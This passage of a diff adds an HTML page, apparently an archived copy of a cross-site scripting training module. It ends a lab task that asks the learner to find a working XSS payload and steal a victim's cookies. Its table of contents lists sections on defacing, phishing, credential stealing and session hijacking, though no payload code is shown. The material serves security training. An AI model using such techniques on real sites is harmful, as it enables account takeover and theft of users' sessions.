+<li>Find a working XSS payload that executes JavaScript code on the target's browser</li>
+<li>Using the <code>Session Hijacking</code> techniques, try to steal the victim's cookies, which should contain the flag</li>
+</ol>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">10 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Introduction</span></a><ol class="toc-sub"><li><a href="#section-1-h2-1" data-toc-link="section-1-h2-1">What is XSS</a></li><li><a href="#section-1-h2-2" data-toc-link="section-1-h2-2">XSS Attacks</a></li><li><a href="#section-1-h2-3" data-toc-link="section-1-h2-3">Types of XSS</a></li></ol></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>Stored XSS</span></a><ol class="toc-sub"><li><a href="#section-2-h2-1" data-toc-link="section-2-h2-1">XSS Testing Payloads</a></li></ol></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>Reflected XSS</span></a></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>DOM XSS</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">Source &amp; Sink</a></li><li><a href="#section-4-h2-2" data-toc-link="section-4-h2-2">DOM Attacks</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>XSS Discovery</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">Automated Discovery</a></li><li><a href="#section-5-h2-2" data-toc-link="section-5-h2-2">Manual Discovery</a></li><li><a href="#section-5-h2-3" data-toc-link="section-5-h2-3">Code Review</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>Defacing</span></a><ol class="toc-sub"><li><a href="#section-6-h2-1" data-toc-link="section-6-h2-1">Defacement Elements</a></li><li><a href="#section-6-h2-2" data-toc-link="section-6-h2-2">Changing Background</a></li><li><a href="#section-6-h2-3" data-toc-link="section-6-h2-3">Changing Page Title</a></li><li><a href="#section-6-h2-4" data-toc-link="section-6-h2-4">Changing Page Text</a></li></ol></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>Phishing</span></a><ol class="toc-sub"><li><a href="#section-7-h2-1" data-toc-link="section-7-h2-1">XSS Discovery</a></li><li><a href="#section-7-h2-2" data-toc-link="section-7-h2-2">Login Form Injection</a></li><li><a href="#section-7-h2-3" data-toc-link="section-7-h2-3">Cleaning Up</a></li><li><a href="#section-7-h2-4" data-toc-link="section-7-h2-4">Credential Stealing</a></li></ol></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>Session Hijacking</span></a><ol class="toc-sub"><li><a href="#section-8-h2-1" data-toc-link="section-8-h2-1">Blind XSS Detection</a></li><li><a href="#section-8-h2-2" data-toc-link="section-8-h2-2">Loading a Remote Script</a></li><li><a href="#section-8-h2-3" data-toc-link="section-8-h2-3">Session Hijacking</a></li></ol></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>XSS Prevention</span></a><ol class="toc-sub"><li><a href="#section-9-h2-1" data-toc-link="section-9-h2-1">Front-end</a></li><li><a href="#section-9-h2-2" data-toc-link="section-9-h2-2">Back-end</a></li></ol></li><li><a href="#section-10" data-toc-link="section-10"><span class="toc-num">10</span><span>Skills Assessment</span></a></li></ol>
+    <div class="toc-foot"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><path d="M12 8h.01"/></svg> Daftar isi mengikuti posisi baca Anda.</span></div>
+  </aside>
+</div>
+
+<nav class="module-nav" aria-label="Navigasi modul">
+  <a class="module-nav-link prev" href="../cracking-passwords-with-hashcat/"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M19 12H5"/><path d="m11 18-6-6 6-6"/></svg> Sebelumnya</span><strong>Cracking Passwords with Hashcat</strong></a>
+  <a class="module-nav-link next" href="../dacl-attacks-i/"><span>Berikutnya <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></span><strong>DACL Attacks I</strong></a>
+</nav>
+    </main>
+    <footer class="site-footer">
+      <span>HTB Academy Library · arsip pembelajaran cybersecurity</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> Bookmark disimpan di browser ini</span>
+    </footer>
+  </div>
+</div>
+
+<div class="search-modal" id="search-modal" hidden>
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-labelledby="search-title">
+    <div class="search-head">
+      <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg>
+      <input id="search-input" type="search" placeholder="Cari modul, topik, atau isi materi…" autocomplete="off" spellcheck="false" aria-label="Cari modul, topik, atau isi materi">
+      <button class="icon-btn" type="button" data-search-close aria-label="Tutup pencarian"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    </div>
+    <div class="search-body" id="search-results">
+      <div class="search-hint"><span>Ketik minimal 2 karakter.</span><span><kbd>↑</kbd><kbd>↓</kbd> navigasi <kbd>Enter</kbd> buka</span></div>
+    </div>
+    <div class="search-foot">Pencarian mencakup seluruh modul dan judul bagian materi.</div>
+  </div>
+</div>
+
+<div class="lightbox" id="lightbox" hidden>
+  <div class="lightbox-backdrop" data-lightbox-close></div>
+  <figure class="lightbox-figure">
+    <button class="icon-btn lightbox-close" type="button" data-lightbox-close aria-label="Tutup gambar"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    <img id="lightbox-img" alt="">
+    <figcaption><span id="lightbox-caption"></span><a id="lightbox-download" href="#" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh gambar</a></figcaption>
+  </figure>
+</div>
+
+<script src="../../assets/js/catalog.js"></script>
+<script src="../../assets/js/app.js"></script>
+</body>
+</html>
